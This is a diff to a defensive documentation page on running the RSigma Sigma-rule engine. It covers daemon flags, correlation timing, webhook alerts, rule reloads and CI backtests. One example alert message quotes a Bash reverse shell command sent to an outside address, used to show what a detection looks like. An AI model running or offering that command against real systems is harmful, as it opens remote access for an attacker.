@@ -14,7 +14,7 @@ badges: ["Linux servers", "log pipelines"]
 
 [RSigma](https://github.com/timescale/rsigma) evaluates Sigma rules on events as they arrive, with no query language in between. It suits logs that stay out of your SIEM, such as high-volume sources you can't afford to index, and teams that have no SIEM. Events aren't stored. Send the same logs to object storage or a [data lake](/docs/datalake), or you'll have an alert and nothing to investigate it with. The Studio and the test events in this handbook run on the same engine.
 
-The commands below ran on version 0.31.0. Pin the version and read the changelog before you upgrade, as recent releases changed defaults such as the listening address.
+Every command here ran on RSigma 0.31.0. Pin the version and read the changelog before you upgrade, as recent releases changed defaults such as the listening address.
 
 ## Log shipper to alert
 
@@ -36,7 +36,7 @@ rsigma engine daemon -r rules/ --strict-rules \
   --dlq file:///var/log/rsigma/undelivered.ndjson
 ```
 
-Set `--input` yourself. The default is `stdin`, which systemd closes at once, and the daemon then exits. On any address but loopback it refuses to start without TLS and a token. Whoever can post events can also trigger alerts. The project documents a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md).
+Without `--input` the daemon exits at once under systemd. It reads `stdin` by default, and systemd closes that. On any address but loopback it refuses to start without TLS and a token. Whoever can post events can also trigger alerts. The project documents a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md).
 
 A new rule sees only events that arrive after it loads. To look back, run `rsigma engine eval -r rules/ -e @events.ndjson` over the stored logs.
 
@@ -93,7 +93,7 @@ A raw syslog line gives you `hostname`, `appname` and the text, with no user or 
 
 ## Correlation state
 
-The daemon counts in a sliding window for each `group-by` value and evaluates it on each event. The examples here use this rule.
+Correlations count on event time, in a sliding window for each `group-by` value. This rule alerts on five failed logins from one address.
 
 ```yaml
 title: sshd failed password
@@ -135,7 +135,7 @@ Before reading on, look at these five events, one failure a day, and try to say 
 > [!SUCCESS]- Show the answer
 > `time` isn't one of the field names RSigma looks for, such as `@timestamp`, `timestamp` and `EventTime`. It falls back to the clock of the machine it runs on, and all five events arrive in the same second. With `--timestamp-field time` the alert goes away. The same happens on a live stream when a shipper reconnects and sends an hour of backlog.
 
-Three more settings change what a correlation reports.
+Restarts, repeat alerts and missing fields also change what a correlation reports.
 
 | Setting | Without it |
 | --- | --- |
@@ -166,15 +166,15 @@ A Bash reverse shell on `web01` sends the text below.
 Bash reverse shell (high) on web01.example.com: bash -i >& /dev/tcp/192.0.2.10/443
 ```
 
-`detection.event` is filled only with `--include-event`. Without it the server's name is blank in the message. Correlations need a second entry with `kind: correlation`, where `${correlation.group_key.src_ip}` holds the address.
+The server's name is blank in the message unless you pass `--include-event`, which fills `detection.event`. Correlations need a second entry with `kind: correlation`, where `${correlation.group_key.src_ip}` holds the address.
 
 Webhooks can lose alerts. RSigma tries each delivery three times by default and drops new ones while the queue is full, so treat the detections file as the record and ship it to wherever your team [triages alerts](/docs/scoring).
 
 ## Rule changes
 
-The daemon reloads when a file in the rule folder changes. By default it logs a file it can't parse, leaves that rule out and counts the reload as a success. In a test with one broken file, the daemon went from three detection rules to two while `rsigma_reloads_failed_total` stayed at 0.
+A broken rule file takes its rule out of the running daemon. It reloads when a file in the rule folder changes, logs the one it can't parse, and counts the reload as a success. In a test with one broken file, the daemon went from three detection rules to two while `rsigma_reloads_failed_total` stayed at 0.
 
-`--strict-rules` refuses the file. The three rules keep running and the counter goes up, so alert on it, as the daemon stays on yesterday's rules until someone fixes the file.
+`--strict-rules` refuses the file. All three rules keep running and the counter goes up, so alert on it, as the daemon stays on yesterday's rules until someone fixes the file.
 
 ## Backtests in CI
 
@@ -201,7 +201,7 @@ rsigma rule backtest -r rules/ --corpus tests/ \
   --expectations expectations.yml --junit backtest.xml
 ```
 
-The last entry is there because a backtest counts matches of the base rule, which the daemon keeps to itself. Without it the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request.
+A backtest also counts matches of a correlation's base rule, which the daemon keeps to itself. Without the last entry the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request.
 
 <Cards>
   <Card href="/docs/detection-as-code/testing">Test layers and a pull request workflow for a rule repository.</Card>
